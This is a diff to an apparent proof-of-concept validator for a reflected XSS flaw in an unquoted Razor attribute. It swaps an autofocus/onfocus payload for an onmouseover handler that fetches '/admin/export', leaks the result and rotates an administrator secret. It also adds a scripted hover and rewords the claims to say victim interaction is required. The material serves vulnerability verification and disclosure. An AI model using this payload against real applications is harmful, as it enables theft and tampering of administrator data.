@@ -27,7 +27,7 @@ const instances = [
 
 function payloadFor(instance) {
   return [
-    'x autofocus onfocus=',
+    'x onmouseover=',
     `document.getElementById('execution').textContent='XSS_EXECUTED_${instance.id}';`,
     "setTimeout(()=>fetch('/admin/export').then(r=>r.text()).then(t=>{",
     "document.getElementById('leak').textContent=t;",
@@ -101,6 +101,7 @@ async function validateInstance(browser, instance) {
   await admin.goto(craftedUrl, { waitUntil: 'domcontentloaded' });
   const unsafeAttributes = await admin.locator('#target').evaluate((element) =>
     Object.fromEntries([...element.attributes].map((attribute) => [attribute.name, attribute.value])));
+  await admin.hover('#target');
   await admin.waitForFunction(
     (id) => document.getElementById('execution')?.textContent === `XSS_EXECUTED_${id}`,
     instance.id,
@@ -127,11 +128,11 @@ async function validateInstance(browser, instance) {
     anonymousScreenshotDenied: anonymousBody.includes('403 Forbidden'),
     attackerRequiresNoApplicationSession: true,
     administratorCookieHttpOnly: cookies.some((cookie) => cookie.name === 'prn-session' && cookie.httpOnly),
-    quotedControlSingleAttribute: !Object.hasOwn(quotedAttributes, 'autofocus') && !Object.hasOwn(quotedAttributes, 'onfocus'),
+    quotedControlSingleAttribute: !Object.hasOwn(quotedAttributes, 'onmouseover'),
     quotedControlDidNotExecute: quotedExecution === 'No client action observed' && quotedLeak.includes('has not been loaded') && quotedAfter.includes('has not been loaded'),
     quotedControlStateUnchanged: quotedState.adminApiKey === instance.initialSecret,
-    unquotedAttributeSplit: Object.hasOwn(unsafeAttributes, 'autofocus') && typeof unsafeAttributes.onfocus === 'string' && unsafeAttributes.onfocus.includes(`XSS_EXECUTED_${instance.id}`),
-    naturalAutofocusExecution: execution === `XSS_EXECUTED_${instance.id}`,
+    unquotedAttributeSplit: typeof unsafeAttributes.onmouseover === 'string' && unsafeAttributes.onmouseover.includes(`XSS_EXECUTED_${instance.id}`),
+    victimHoverExecution: execution === `XSS_EXECUTED_${instance.id}`,
     protectedSecretRead: beforeExport === instance.initialSecret,
     protectedSecretChanged: afterExport === instance.rotatedSecret,
     processStateChanged: state.adminApiKey === instance.rotatedSecret,
@@ -235,8 +236,8 @@ async function validateInstance(browser, instance) {
       claimBoundary: {
         established: [
           'An unauthenticated attacker can place the payload entirely in a reflected query value; no storage or application session is required for the attacker.',
-          'A logged-in administrator opening the crafted top-level URL causes the unquoted Razor attribute to split into autofocus and onfocus attributes.',
-          'The browser naturally fires the injected focus handler, which reads and changes instance-specific administrator-only state.',
+          'A logged-in administrator opening the crafted top-level URL causes the unquoted Razor attribute to split into a real onmouseover attribute.',
+          'The administrator interaction represented by hovering the document action fires the injected handler, which reads and changes instance-specific administrator-only state.',
           'The identical quoted dynamic attribute remains a single inert attribute and leaves protected state unchanged.',
           'The chain reproduces independently in two isolated application processes with reciprocal cookie rejection.',
         ],
@@ -253,7 +254,7 @@ async function validateInstance(browser, instance) {
       'PRN_REFLECTED_GATE=PASS',
       'ATTACKER_APPLICATION_PRIVILEGES=NONE',
       'ADMINISTRATOR_INTERACTION=CRAFTED_TOP_LEVEL_URL',
-      'NATURAL_AUTOFOCUS_EXECUTION=PASS',
+      'VICTIM_HOVER_EXECUTION=PASS',
       'QUOTED_CONTROL=PASS',
       'PROTECTED_READ_WRITE=PASS',
       'R4_MULTI_INSTANCE_GATE=PASS',
